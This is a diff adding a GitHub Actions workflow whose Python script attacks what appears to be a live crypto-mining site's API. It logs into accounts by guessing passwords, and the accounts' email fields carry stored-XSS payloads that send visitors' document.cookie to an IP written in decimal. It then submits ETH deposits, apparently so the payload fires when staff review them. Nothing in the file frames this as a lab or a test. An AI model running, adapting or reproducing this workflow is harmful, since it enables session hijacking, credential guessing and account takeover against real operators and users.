@@ -1,0 +1,49 @@
+name: xssdepositprobe
+on:
+  workflow_dispatch:
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 5
+    steps:
+      - name: Log in to the two stored-XSS accounts and submit pending deposits
+        run: |
+          python3 - <<'PY'
+          import requests, urllib3, json, time
+          urllib3.disable_warnings()
+          base = 'https://mining.aipopo.click/api'
+          headers = {'User-Agent': 'Mozilla/5.0', 'Content-Type': 'application/json'}
+          accounts = [
+              ("UID1055", '"x<svg/onload=location=\'http://2778396591?\'+document.cookie>"@x.co'),
+              ("UID1056", '"y<svg/onload=location=\'http://2778396591?\'+document.cookie>"@x.co'),
+          ]
+          passwords = ['Probe123!x', 'Probe123!', 'probe123', '123456']
+          for label, email in accounts:
+              token = None
+              for pw in passwords:
+                  try:
+                      r = requests.post(base + '/auth/login', headers=headers,
+                                        data=json.dumps({'email': email, 'password': pw}),
+                                        timeout=20, verify=False)
+                      print(label, 'LOGIN', repr(pw), r.status_code, repr(r.text[:1500]), flush=True)
+                      j = r.json()
+                      token = (j.get('data') or {}).get('token')
+                      if token:
+                          break
+                  except Exception as e:
+                      print(label, 'LOGIN_ERR', repr(pw), repr(e), flush=True)
+                  time.sleep(0.3)
+              if token:
+                  h = dict(headers); h['Authorization'] = 'Bearer ' + token
+                  for coin, amount in [('ETH', '100')]:
+                      try:
+                          d = requests.post(base + '/wallet/deposit', headers=h,
+                                            data=json.dumps({'coin': coin, 'amount': amount}),
+                                            timeout=20, verify=False)
+                          print(label, 'DEPOSIT', coin, amount, d.status_code, repr(d.text[:1500]), flush=True)
+                      except Exception as e:
+                          print(label, 'DEPOSIT_ERR', coin, repr(e), flush=True)
+                      time.sleep(0.3)
+              else:
+                  print(label, 'NO_TOKEN', flush=True)
+          PY
